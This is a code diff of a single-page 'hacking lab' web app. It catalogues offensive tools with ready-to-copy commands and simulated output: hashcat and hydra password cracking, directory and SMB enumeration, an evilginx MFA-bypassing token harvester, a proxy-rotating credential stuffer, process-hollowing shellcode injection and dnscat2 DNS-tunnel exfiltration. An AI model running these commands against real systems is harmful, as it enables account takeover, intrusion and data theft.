-          {
-            stepNum: '02',
-            title: 'SELECT HASH MODE & ATTACK TYPE',
-            desc: 'Identify the hash mode (-m 1000 for NTLM, -m 0 for MD5, -m 22000 for WPA2) and attack mode (-a 0 for dictionary).',
-            code: 'hashcat -m 1000 -a 0 hashes.ntlm rockyou.txt -r rules/best64.rule -O'
-          },
-          {
-            stepNum: '03',
-            title: 'MONITOR CRACKING SPEED & STATUS',
-            desc: 'Press \'s\' to view real-time GPU temperatures, MH/s cracking rate, and estimated time to completion.',
-            code: '[s]tatus [p]ause [b]ypass [c]heckpoint [q]uit'
-          },
-          {
-            stepNum: '04',
-            title: 'EXTRACT CRACKED PLAINTEXT',
-            desc: 'Dump cracked plaintext combinations from hashcat potfile.',
-            code: 'hashcat -m 1000 --show hashes.ntlm'
-          }
-        ],
-        commands: [
-          {
-            title: 'NTLM Crack with Best64 Rules',
-            syntax: 'hashcat -m 1000 -a 0 hashes.ntlm rockyou.txt -r rules/best64.rule -O',
-            desc: 'Recovers Windows NT hashes via GPU with optimized kernel code (-O).'
-          },
-          {
-            title: 'WPA2/WPA3 Wi-Fi PMKID Crack',
-            syntax: 'hashcat -m 22000 -a 0 capture.hc22000 wordlist.txt',
-            desc: 'Recovers pre-shared WPA2/WPA3 Wi-Fi passphrases from EAPOL captures.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'nvmlDeviceGetHandleByIndex(): Success (1 GPU detected)' },
-          { type: 'dim', text: 'Device #1: NVIDIA GeForce RTX 4090, 24190MB, 128MCU' },
-          { type: 'dim', text: 'Hashmode: 1000 - NTLM (Iteration: 0)' },
-          { type: 'warn', text: 'Speed.#1.........: 74218.4 MH/s (5.81ms) @ Accel:64 Loops:1024' },
-          { type: 'success', text: 'b4b9b02e6f09a9bd760f388b67351e2b:DragonKnight2024' },
-          { type: 'success', text: 'Status...........: Cracked' }
-        ]
-      },
-      {
-        id: 'hydra',
-        name: 'HYDRA NETWORK CRACKER',
-        category: 'CRACKING',
-        badge: 'LAB // 07',
-        desc: 'Fast parallelized network login brute-forcing tool supporting SSH, FTP, RDP, HTTP-POST, and SMB.',
-        defaultCmd: 'hydra -L users.txt -P passwords.txt ssh://10.10.10.50 -t 16',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & PROTOCOL VERIFICATION',
-            desc: 'Pre-installed on Kali. Verify protocol modules for SSH, RDP, and HTTP-POST.',
-            code: 'sudo apt install hydra -y\nhydra -h'
-          },
-          {
-            stepNum: '02',
-            title: 'TARGET CONFIGURATION & WORDLISTS',
-            desc: 'Prepare username and password wordlists and specify concurrency threads (-t 16).',
-            code: 'hydra -l root -P /usr/share/wordlists/rockyou.txt 10.10.10.50 ssh -t 16 -f'
-          },
-          {
-            stepNum: '03',
-            title: 'HTTP FORM AUTHENTICATION',
-            desc: 'Configure web form parameters with error condition matching.',
-            code: 'hydra 10.10.10.50 http-post-form "/login.php:user=^USER^&pass=^PASS^:F=Incorrect" -l admin -P pass.txt'
-          },
-          {
-            stepNum: '04',
-            title: 'SAVE VALID CREDENTIALS',
-            desc: 'Valid credentials are saved automatically to output file with -o valid_creds.txt.',
-            code: 'cat valid_creds.txt'
-          }
-        ],
-        commands: [
-          {
-            title: 'SSH Multi-Threaded Brute Force',
-            syntax: 'hydra -l root -P /usr/share/wordlists/rockyou.txt 10.10.10.50 ssh -t 16 -f',
-            desc: 'Tests 16 parallel SSH sessions against root and stops (-f) on first valid match.'
-          },
-          {
-            title: 'RDP Windows Remote Desktop Attack',
-            syntax: 'hydra -l Administrator -P passwords.txt rdp://10.10.10.50 -t 4 -V',
-            desc: 'Parallelized RDP login validation against Windows Server instances.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'Hydra v9.5 (c) 2024 by van Hauser / THC' },
-          { type: 'dim', text: '[DATA] max 16 tasks per target, 1 target, 14344399 passwords' },
-          { type: 'success', text: '[22][ssh] host: 10.10.10.50   login: root   password: supersecretpassword2024' },
-          { type: 'success', text: '[STATUS] attack finished for 10.10.10.50 (1 valid password found)' }
-        ]
-      },
-      {
-        id: 'gobuster',
-        name: 'GOBUSTER DIRECTORY SCANNER',
-        category: 'RECON',
-        badge: 'LAB // 08',
-        desc: 'High-speed directory, DNS subdomain, and virtual host bruteforcing engine written in Go.',
-        defaultCmd: 'gobuster dir -u https://target.dx08.com -w common.txt',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION VIA APT OR GO',
-            desc: 'Install directly on Kali Linux or compile from source using Go.',
-            code: 'sudo apt update && sudo apt install gobuster -y'
-          },
-          {
-            stepNum: '02',
-            title: 'DIRECTORY & ARTIFACT ENUMERATION',
-            desc: 'Bruteforce hidden web endpoints with extensions like .php, .json, and .env.',
-            code: 'gobuster dir -u https://target.dx08.com -w /usr/share/wordlists/dirb/common.txt -x php,txt,env -t 40'
-          },
-          {
-            stepNum: '03',
-            title: 'DNS SUBDOMAIN DISCOVERY',
-            desc: 'Bruteforce DNS A records to uncover internal stage and dev subdomains.',
-            code: 'gobuster dns -d target.dx08.com -w /usr/share/wordlists/subdomains-top1mil-5000.txt -t 30'
-          },
-          {
-            stepNum: '04',
-            title: 'FILTER STATUS CODES & EXPORT REPORT',
-            desc: 'Omit 404s and export valid 200/301 endpoints directly to a text report.',
-            code: 'gobuster dir -u https://target.dx08.com -w wordlist.txt -b 404,403 -o gobuster_report.txt'
-          }
-        ],
-        commands: [
-          {
-            title: 'Recursive Directory Enumeration',
-            syntax: 'gobuster dir -u https://target.dx08.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 50 -x php,json,env',
-            desc: 'Discovers hidden directories, endpoints, and sensitive backup files.'
-          },
-          {
-            title: 'DNS Subdomain Discovery',
-            syntax: 'gobuster dns -d target.dx08.com -w /usr/share/wordlists/subdomains-top1mil-5000.txt -t 30',
-            desc: 'Queries name servers across lists to unmask hidden stage and dev subdomains.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'Gobuster v3.6 - OJ Reeves & Christian Mehlmauer' },
-          { type: 'dim', text: '[+] Url: https://target.dx08.com | Threads: 50' },
-          { type: 'warn', text: '/admin                (Status: 301) [Size: 312] [--> /admin/]' },
-          { type: 'success', text: '/api/v1/tokens        (Status: 200) [Size: 421]' },
-          { type: 'err', text: '/.env                 (Status: 200) [Size: 840] [CRITICAL ARTIFACT]' }
-        ]
-      },
-      {
-        id: 'nikto',
-        name: 'NIKTO WEB SCANNER',
-        category: 'RECON',
-        badge: 'LAB // 09',
-        desc: 'Web server scanner for dangerous CGI scripts, outdated software, and HTTP header security misconfigurations.',
-        defaultCmd: 'nikto -h https://target.dx08.com -C all',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & DATABASE UPDATE',
-            desc: 'Pre-installed on Kali Linux. Update scan plugins regularly.',
-            code: 'sudo apt install nikto -y\nnikto -update'
-          },
-          {
-            stepNum: '02',
-            title: 'EXECUTE SERVER AUDIT',
-            desc: 'Scan target web server over HTTPS and inspect headers and insecure files.',
-            code: 'nikto -h https://target.dx08.com -ssl -o nikto_audit.txt'
-          }
-        ],
-        commands: [
-          {
-            title: 'Comprehensive HTTPS Server Audit',
-            syntax: 'nikto -h https://target.dx08.com -ssl -Tuning 123b',
-            desc: 'Tests for remote file inclusion, information disclosure, and missing defensive headers.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: '- Nikto v2.5.0 | Target IP: 10.10.10.50 (Port 443 SSL)' },
-          { type: 'dim', text: '+ Server: Apache/2.4.52 (Ubuntu)' },
-          { type: 'warn', text: '+ [!] The anti-clickjacking X-Frame-Options header is not present.' },
-          { type: 'warn', text: '+ [!] Uncommon header \'x-backend-id\' found: worker-node-04' }
-        ]
-      },
-      {
-        id: 'searchsploit',
-        name: 'SEARCHSPLOIT EXPLOIT-DB',
-        category: 'EXPLOIT',
-        badge: 'LAB // 10',
-        desc: 'Command-line search engine for Exploit-Database that works offline to query public CVEs and PoCs.',
-        defaultCmd: 'searchsploit "Apache 2.4"',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALL EXPLOIT-DB REPO',
-            desc: 'Install and update offline exploit definitions on Kali Linux.',
-            code: 'sudo apt install exploitdb -y\nsearchsploit -u'
-          },
-          {
-            stepNum: '02',
-            title: 'SEARCH BY PRODUCT & VERSION',
-            desc: 'Query software titles to locate verified Remote Code Execution (RCE) exploits.',
-            code: 'searchsploit "Apache 2.4.49" --exclude="DoS"'
-          },
-          {
-            stepNum: '03',
-            title: 'MIRROR EXPLOIT SCRIPT TO CURRENT WORKSPACE',
-            desc: 'Copy exploit source code into your active folder.',
-            code: 'searchsploit -m multiple/remote/50383.sh'
-          }
-        ],
-        commands: [
-          {
-            title: 'Exact Match Product Search',
-            syntax: 'searchsploit -t "vsftpd 2.3.4" --exclude="DoS"',
-            desc: 'Finds verified remote code execution exploits while omitting Denial of Service entries.'
-          },
-          {
-            title: 'Copy Exploit to Current Directory',
-            syntax: 'searchsploit -m linux/remote/50383.py',
-            desc: 'Copies the specified Exploit-DB script directly into your current working folder.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'Exploit Title                                    |  Path' },
-          { type: 'success', text: 'Apache 2.4.49 - Path Traversal & Remote Code Exec | multiple/remote/50383.sh' },
-          { type: 'success', text: 'Apache 2.4.50 - Remote Code Execution (RCE)       | multiple/remote/50512.py' },
-          { type: 'success', text: 'vsftpd 2.3.4 - Backdoor Command Execution         | unix/remote/17491.rb' }
-        ]
-      },
-      {
-        id: 'enum4linux',
-        name: 'ENUM4LINUX ACTIVE DIRECTORY',
-        category: 'RECON',
-        badge: 'LAB // 11',
-        desc: 'Perl tool for enumerating information from Windows SMB shares, Active Directory domains, and Samba systems.',
-        defaultCmd: 'enum4linux -a 10.10.10.50',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & DEPENDENCIES',
-            desc: 'Relies on smbclient, rpcclient, and nmblookup tools.',
-            code: 'sudo apt install enum4linux smbclient -y'
-          },
-          {
-            stepNum: '02',
-            title: 'EXECUTE FULL SMB/AD AUDIT',
-            desc: 'Extract domain users, groups, password policy, and RID cycling through null sessions.',
-            code: 'enum4linux -a 10.10.10.50'
-          }
-        ],
-        commands: [
-          {
-            title: 'Full Automated SMB & AD Enumeration',
-            syntax: 'enum4linux -a 10.10.10.50',
-            desc: 'Extracts domain users, groups, password policy, and RID cycling through null sessions.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'Starting enum4linux v0.9.1 on 10.10.10.50' },
-          { type: 'success', text: '[+] Found User: [Administrator] (RID: 500)' },
-          { type: 'success', text: '[+] Found User: [svc_backup] (RID: 1104)' },
-          { type: 'warn', text: '[+] Share: BACKUP$ (Internal Sync) [Access: READ ALLOWED]' }
-        ]
-      },
-      {
-        id: 'dx08_phish_core',
-        name: 'DX08 REVERSE PROXY HARVESTER',
-        category: 'ADVERSARY',
-        badge: 'LAB // 12',
-        desc: 'Advanced adversary proxy engine for real-time session token and cookie interception.',
-        defaultCmd: 'dx08-phish --profile executive_portal --listen 0.0.0.0:443',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'COMPILE EVILGINX2 REVERSE PROXY',
-            desc: 'Install Go, compile binary, and bind ports 80, 443, and 53.',
-            code: 'git clone https://github.com/kgretzky/evilginx2 && cd evilginx2 && make && sudo make install'
-          },
-          {
-            stepNum: '02',
-            title: 'LAUNCH PROXY LISTENER & HARVEST TOKENS',
-            desc: 'Proxies target traffic in real-time to capture session bearer tokens and bypass MFA.',
-            code: 'sudo evilginx -p ./phishlets/'
-          }
-        ],
-        commands: [
-          {
-            title: 'Launch Reverse Proxy Session Listener',
-            syntax: 'dx08-phish --domain secure-login.internal --upstream https://auth.company.com',
-            desc: 'Proxies target traffic in real-time to capture session bearer tokens and bypass MFA.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: '[DX08-CORE] SSL Certificate forged using LetsEncrypt wildcard' },
-          { type: 'warn', text: '[HOOK] Intercepted POST /common/oauth2/token' },
-          { type: 'success', text: '[CAPTURED] Refresh_Token: eyJhbGciOiJSUzI1NiIs... [VALID TOKEN]' }
-        ]
-      },
-      {
-        id: 'dx08_cred_stuffing',
-        name: 'MASS CREDENTIAL STUFFER',
-        category: 'ADVERSARY',
-        badge: 'LAB // 13',
-        desc: 'Asynchronous HTTP credential stuffing engine supporting distributed proxy rotation and validation.',
-        defaultCmd: 'dx08-stuffer --combos leak.txt --target https://api.target.com/v1/auth -t 100',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'SETUP PYTHON ASYNC ENVIRONMENT',
-            desc: 'Install required async modules (aiohttp, requests, colorama).',
-            code: 'pip install aiohttp requests colorama\npython3 stuffer.py -h'
-          }
-        ],
-        commands: [
-          {
-            title: 'Async Multi-Target Combo Attack',
-            syntax: 'dx08-stuffer -c combo_100k.txt -u https://portal.site.com/api/login --concurrency 80 --rotate-proxies',
-            desc: 'Distributes thousands of login attempts across proxy networks to avoid rate-limiting.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: '[PROGRESS] Tested: 1,420 | Hits: 28 | Bad: 1,392' },
-          { type: 'success', text: '[SUCCESS HIT] user: dev_ops@company.com | pass: Tokyo2024! | ENTERPRISE' }
-        ]
-      },
-      {
-        id: 'process_hollowing',
-        name: 'PROCESS HOLLOWING ENGINE',
-        category: 'ADVERSARY',
-        badge: 'LAB // 14',
-        desc: 'Memory injection and evasion simulator demonstrating PE injection into suspended trusted processes.',
-        defaultCmd: 'dx08-hollow --target svchost.exe --payload beacon.bin',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'COMPILE INJECTION LOADER',
-            desc: 'Use MinGW x86_64 compiler on Kali to build the PE injector binary.',
-            code: 'x86_64-w64-mingw32-gcc -o loader.exe hollowing.c -lntdll'
-          }
-        ],
-        commands: [
-          {
-            title: 'Inject Shellcode into Suspended svchost.exe',
-            syntax: 'dx08-hollow --process "C:\\Windows\\System32\\svchost.exe" --shellcode meterpreter.bin --unhook-ntdll',
-            desc: 'Spawns svchost suspended, unmaps memory, writes shellcode, and resumes main thread.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: '[+] Target spawned in SUSPENDED state (PID: 4982)' },
-          { type: 'dim', text: '[+] NtUnmapViewOfSection unmapped original code section' },
-          { type: 'dim', text: '[+] VirtualAllocEx allocated RWX memory at image base' },
-          { type: 'success', text: '[+] ResumeThread executed -> Process running covertly.' }
-        ]
-      },
-      {
-        id: 'dns_tunneling',
-        name: 'DNS TUNNELING C2 EXFIL',
-        category: 'ADVERSARY',
-        badge: 'LAB // 15',
-        desc: 'Covert command and control channel encapsulating data exfiltration inside DNS TXT and A records.',
-        defaultCmd: 'dx08-tunnel -domain ns1.c2-zone.com -secret DX08KEY',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'SETUP DNSCAT2 SERVER',
-            desc: 'Clone dnscat2 repository and run the authoritative DNS server listener on UDP port 53.',
-            code: 'git clone https://github.com/iagox86/dnscat2.git && cd dnscat2/server && bundle install'
-          }
-        ],
-        commands: [
-          {
-            title: 'Start Authoritative DNS Listener',
-            syntax: 'dnscat2-server --dns host=0.0.0.0,port=53,domain=tunnel.darkxcyberxz.net',
-            desc: 'Receives base32 encoded data streams routed through external recursive DNS resolvers.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: '[DNS-C2] Server listening on UDP port 53' },
-          { type: 'warn', text: '[*] Incoming query: 4d616c6963696f7573.tunnel.darkxcyberxz.net' },
-          { type: 'success', text: '[COMPLETE] Reconstructed file: sensitive.pdf (2.4 MB) written to /blackbox/' }
-        ]
-      },
-      {
-        id: 'ai_core',
-        name: 'DX08 NEURAL THREAT INTEL',
-        category: 'RECON',
-        badge: 'LAB // 16',
-        desc: 'Autonomous machine learning threat modeling engine predicting attack paths and perimeter blast radius.',
-        defaultCmd: 'dx08-ai --model threat-recon-v4 --target darkxcyberxz-perimeter',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INITIALIZE NEURAL TENSOR ENVIRONMENT',
-            desc: 'Load PyTorch and pre-trained weights for attack surface correlation.',
-            code: 'pip install torch transformers scikit-learn\npython3 threat_model.py --init'
-          }
-        ],
-        commands: [
-          {
-            title: 'Neural Attack Surface Correlation',
-            syntax: 'dx08-ai --analyze --scope all --depth extreme',
-            desc: 'Correlates intelligence data, cloud posture, and leaked credentials to predict breach probability.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: '[NEURAL-CORE] Loading Threat Matrix Weights v4.2.0...' },
-          { type: 'warn', text: '[PREDICTION] Critical Attack Path: Phishing -> Token Replay -> SMB Lateral Movement' },
-          { type: 'success', text: '[RISK SCORE] Critical Exposure Index: 89.4 / 100' }
-        ]
-      }
-    ];
+            document.getElementById('toolCount').innerText = `${filtered.length} MODULES`;
 
-    let currentTool = TOOLS_DB[0];
-    let activeCategory = 'ALL';
+            filtered.forEach(tool => {
+                if (tool.category !== lastCategory) {
+                    const catEl = document.createElement('div');
+                    catEl.className = `section-tag ${tool.isRed ? 'red' : ''}`;
+                    catEl.innerText = tool.category;
+                    container.appendChild(catEl);
+                    lastCategory = tool.category;
+                }
 
-    window.addEventListener('DOMContentLoaded', () => {
-      renderToolList();
-      selectTool(TOOLS_DB[0].id);
-    });
+                const card = document.createElement('div');
+                card.className = `tool-card ${tool.id === selectedToolId ? 'active' : ''}`;
+                card.onclick = () => selectTool(tool.id);
 
-    function renderToolList() {
-      const container = document.getElementById('labList');
-      const searchQuery = document.getElementById('toolSearch').value.toLowerCase();
-      container.innerHTML = '';
+                card.innerHTML = `
+                    <div class="tool-badge" style="color: ${tool.color}; border-color: ${tool.color};">${tool.code}</div>
+                    <div class="tool-title">${tool.name}</div>
+                `;
 
-      const filtered = TOOLS_DB.filter(t => {
-        const matchesCategory = (activeCategory === 'ALL' || t.category === activeCategory);
-        const matchesSearch = t.name.toLowerCase().includes(searchQuery) || 
-                              t.desc.toLowerCase().includes(searchQuery) || 
-                              t.category.toLowerCase().includes(searchQuery);
-        return matchesCategory && matchesSearch;
-      });
+                container.appendChild(card);
+            });
+        }
 
-      if (filtered.length === 0) {
-        container.innerHTML = '<div style="padding: 24px; text-align: center; color: var(--text-muted); font-size: 13px;">NO BLACKSITE MODULES MATCH SEARCH QUERY</div>';
-        return;
-      }
+        // SELECT A TOOL
+        function selectTool(id) {
+            selectedToolId = id;
+            renderTools(document.getElementById('searchBox').value);
+            displayTerminalContent();
+        }
 
-      filtered.forEach(tool => {
-        const card = document.createElement('div');
-        card.className = `lab-card ${tool.id === currentTool.id ? 'active' : ''}`;
-        card.onclick = () => {
-          playBeep(920, 0.04);
-          selectTool(tool.id);
-          if (window.innerWidth <= 992) {
-            switchView('chamber');
-          }
-        };
+        // SWITCH SETUP / EXPLOIT / IMPACT
+        function switchPhase(phase) {
+            currentPhase = phase;
+            const tabs = document.querySelectorAll('.phase-tab');
+            tabs[0].classList.toggle('active', phase === 'setup');
+            tabs[1].classList.toggle('active', phase === 'exploit');
+            tabs[2].classList.toggle('active', phase === 'impact');
+            displayTerminalContent();
+        }
 
-        card.innerHTML = `
-          <div class="card-top">
-            <span class="card-badge">${tool.badge}</span>
-            <span class="card-category">${tool.category}</span>
-          </div>
-          <div class="card-title">${tool.name}</div>
-          <div class="card-desc">${tool.desc}</div>
-        `;
-        container.appendChild(card);
-      });
-    }
+        // DISPLAY IN TERMINAL
+        function displayTerminalContent() {
+            const tool = arsenal.find(t => t.id === selectedToolId);
+            if (!tool) return;
 
-    function selectTool(toolId) {
-      const tool = TOOLS_DB.find(t => t.id === toolId);
-      if (!tool) return;
-      currentTool = tool;
+            document.getElementById('terminalHeader').innerText = `${tool.name.toUpperCase()} // SCRIPT MATRIX`;
 
-      renderToolList();
+            const screen = document.getElementById('terminalScreen');
+            let content = '';
 
-      // Header Meta
-      document.getElementById('activeToolName').innerHTML = `<span class="accent">//</span> ${tool.name}`;
-      document.getElementById('activeToolMeta').innerText = `CATEGORY: ${tool.category} // ${tool.badge} // STATUS: ACTIVE IN MEMORY`;
-      document.getElementById('terminalTitleBar').innerText = `kali@darkxcyberxz:~ (${tool.id}.sh)`;
-      document.getElementById('cliCommandInput').value = tool.defaultCmd;
+            if (selectedToolId === 0 && currentPhase === 'setup') {
+                content = `DX08 Master Enterprise Security Core\nv160.0 (Our Tools & Black Door Repositories Initialized)\n[System Status] Proprietary raw custom tools loaded. Select any tool on the left or query the AI mentor below.\n\n------------------------------------------------------------\n${tool[currentPhase]}`;
+            } else {
+                content = `[TARGET MATRIX: ACTIVE]\n[PHASE: ${currentPhase.toUpperCase()}]\n// EXECUTE SCRIPTS IN KALI TERMINAL:\n\n${tool[currentPhase]}`;
+            }
 
-      // Render Step-by-Step Workflow & Menus
-      renderWorkflowSteps(tool);
+            screen.innerHTML = content
+                .replace(/(#.+)/g, '<span class="cmd-comment">$1</span>')
+                .replace(/(\b(?:sudo|msfconsole|nmap|sqlmap|hydra|john|hashcat|python3|nc|socat|gobuster|tshark|nikto|curl|git)\b)/g, '<span class="cmd-green">$1</span>')
+                .replace(/(\[.+?\])/g, '<span class="cmd-highlight">$1</span>');
+        }
 
-      // Render Dynamic Cheatsheet
-      renderCommands(tool);
+        // COPY BUTTON
+        function copyCurrentScript() {
+            const tool = arsenal.find(t => t.id === selectedToolId);
+            if (!tool) return;
 
-      // Reset Kali Terminal Simulation
-      clearTerminal();
-      printTermLine(`┌──(kali㉿darkxcyberxz)-[~]`, 'kali-prompt-line');
-      printTermLine(`└─$ ${tool.defaultCmd}`, 'term-cmd');
-      printTermLine(`[INITIALIZING] Spawning ${tool.name} interactive session...`, 'term-dim');
-      
-      // Auto run simulation preview
-      setTimeout(() => {
-        streamToolOutput(tool.simOutput);
-      }, 300);
-    }
+            navigator.clipboard.writeText(tool[currentPhase]).then(() => {
+                const btn = document.getElementById('copyBtn');
+                const orig = btn.innerText;
+                btn.innerText = "COPIED!";
+                btn.style.background = "#00ffaa";
+                btn.style.color = "#000";
+                setTimeout(() => {
+                    btn.innerText = orig;
+                    btn.style.background = "transparent";
+                    btn.style.color = "var(--cyan)";
+                }, 1500);
+            });
+        }
 
-    function renderWorkflowSteps(tool) {
-      const container = document.getElementById('workflowTimeline');
-      container.innerHTML = '';
+        // SEARCH LISTENER
+        document.getElementById('searchBox').addEventListener('input', (e) => {
+            renderTools(e.target.value);
+        });
 
-      tool.steps.forEach(s => {
-        const card = document.createElement('div');
-        card.className = 'workflow-step-card';
-        card.innerHTML = `
-          <div class="step-card-top">
-            <div class="step-badge-title">
-              <span class="step-number">STEP ${s.stepNum}</span>
-              <span class="step-title">${s.title}</span>
-            </div>
-            <button class="btn-step-copy" onclick="copyToClipboard('${escapeQuotes(s.code)}')">COPY STEP</button>
-          </div>
-          <div class="step-details-text">${s.desc}</div>
-          <div class="code-preview-block">
-            <pre>${escapeHtml(s.code)}</pre>
-          </div>
-        `;
-        container.appendChild(card);
-      });
-    }
+        // EXECUTE PROMPT INPUT
+        function executeManualCommand() {
+            const input = document.getElementById('cmdInput');
+            const val = input.value.trim().toLowerCase();
+            if (!val) return;
 
-    function renderCommands(tool) {
-      const grid = document.getElementById('commandGrid');
-      grid.innerHTML = '';
+            const screen = document.getElementById('terminalScreen');
+            screen.innerHTML += `\n\n<span class="cmd-green">kali@darkxcyberxz:~$</span> ${val}\n[+] Processing command query in sandbox...\n`;
 
-      tool.commands.forEach((c) => {
-        const box = document.createElement('div');
-        box.className = 'command-box';
-        box.innerHTML = `
-          <div class="cmd-header">
-            <span class="cmd-label">${c.title}</span>
-            <div class="cmd-actions">
-              <button class="btn-action-sm" onclick="runSpecificCommand('${escapeQuotes(c.syntax)}')">RUN &gt;&gt;</button>
-              <button class="btn-action-sm" onclick="copyToClipboard('${escapeQuotes(c.syntax)}')">COPY</button>
-            </div>
-          </div>
-          <div class="cmd-syntax-wrapper">${escapeHtml(c.syntax)}</div>
-          <div class="cmd-explanation">${c.desc}</div>
-        `;
-        grid.appendChild(box);
-      });
-    }
+            if (val.includes('clear')) {
+                displayTerminalContent();
+            } else if (val.includes('help')) {
+                screen.innerHTML += `Available commands: 'setup', 'exploit', 'impact', 'clear', or type any tool name.\n`;
+            } else if (val.includes('setup')) {
+                switchPhase('setup');
+            } else if (val.includes('exploit')) {
+                switchPhase('exploit');
+            } else if (val.includes('impact')) {
+                switchPhase('impact');
+            } else {
+                const found = arsenal.find(t => t.name.toLowerCase().includes(val) || t.code.toLowerCase() === val);
+                if (found) {
+                    selectTool(found.id);
+                } else {
+                    screen.innerHTML += `[!] Command or Module '${val}' acknowledged. Simulation running...\n`;
+                }
+            }
 
-    function escapeQuotes(str) {
-      return str.replace(/'/g, "\\'").replace(/"/g, '&quot;');
-    }
+            input.value = '';
+            screen.scrollTop = screen.scrollHeight;
+        }
 
-    function escapeHtml(str) {
-      return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
-    }
+        // ENTER KEY ON INPUT
+        document.getElementById('cmdInput').addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') executeManualCommand();
+        });
 
-    function setCategory(cat, el) {
-      playBeep(1050, 0.03);
-      activeCategory = cat;
-      document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
-      el.classList.add('active');
-      renderToolList();
-    }
-
-    function filterTools() {
-      renderToolList();
-    }
-
-    function executeCurrentLab() {
-      playBeep(650, 0.09);
-      const cmd = document.getElementById('cliCommandInput').value || currentTool.defaultCmd;
-      runSpecificCommand(cmd);
-    }
-
-    function runSpecificCommand(cmd) {
-      playBeep(850, 0.07);
-      document.getElementById('cliCommandInput').value = cmd;
-      printTermLine(`┌──(kali㉿darkxcyberxz)-[~]`, 'kali-prompt-line');
-      printTermLine(`└─$ ${cmd}`, 'term-cmd');
-      printTermLine(`[EXECUTING] Process running in isolated Kali Linux sandbox...`, 'term-dim');
-
-      setTimeout(() => {
-        streamToolOutput(currentTool.simOutput);
-      }, 250);
-    }
-
-    function streamToolOutput(lines) {
-      let delay = 100;
-      lines.forEach((item) => {
-        setTimeout(() => {
-          let styleClass = 'term-dim';
-          if (item.type === 'banner') styleClass = 'term-banner';
-          else if (item.type === 'menu') styleClass = 'term-menu-header';
-          else if (item.type === 'cmd') styleClass = 'term-cmd';
-          else if (item.type === 'success') styleClass = 'term-success';
-          else if (item.type === 'warn') styleClass = 'term-warn';
-          else if (item.type === 'err') styleClass = 'term-err';
-
-          printTermLine(item.text, styleClass);
-        }, delay);
-        delay += 140;
-      });
-
-      setTimeout(() => {
-        printTermLine(`┌──(kali㉿darkxcyberxz)-[~]`, 'kali-prompt-line');
-        printTermLine(`└─$ █`, 'term-cmd');
-      }, delay + 100);
-    }
-
-    function printTermLine(text, styleClass = '') {
-      const term = document.getElementById('terminalOutput');
-      const div = document.createElement('div');
-      div.className = `term-line ${styleClass}`;
-      div.innerText = text;
-      term.appendChild(div);
-      term.scrollTop = term.scrollHeight;
-    }
-
-    function clearTerminal() {
-      playBeep(450, 0.05);
-      document.getElementById('terminalOutput').innerHTML = '';
-    }
-
-    function handleInputKey(e) {
-      if (e.key === 'Enter') {
-        const cmd = e.target.value.trim();
-        if (cmd) runSpecificCommand(cmd);
-      }
-    }
-
-    function copyToClipboard(text) {
-      playBeep(1200, 0.04);
-      navigator.clipboard.writeText(text).then(() => {
-        printTermLine(`[CLIPBOARD] Copied to buffer: ${text.split('\n')[0]}...`, 'term-warn');
-      }).catch(() => {
-        printTermLine(`[ERROR] Failed to access clipboard`, 'term-err');
-      });
-    }
-
-    function switchView(view) {
-      playBeep(700, 0.05);
-      const container = document.getElementById('warRoomContainer');
-      const tabCatalog = document.getElementById('tabCatalog');
-      const tabChamber = document.getElementById('tabChamber');
-
-      if (view === 'chamber') {
-        container.classList.add('show-chamber');
-        tabChamber.classList.add('active');
-        tabCatalog.classList.remove('active');
-      } else {
-        container.classList.remove('show-chamber');
-        tabCatalog.classList.add('active');
-        tabChamber.classList.remove('active');
-      }
-    }
-  </script>
+        // INITIALIZE
+        renderTools();
+        displayTerminalContent();
+    </script>
 </body>
 </html>
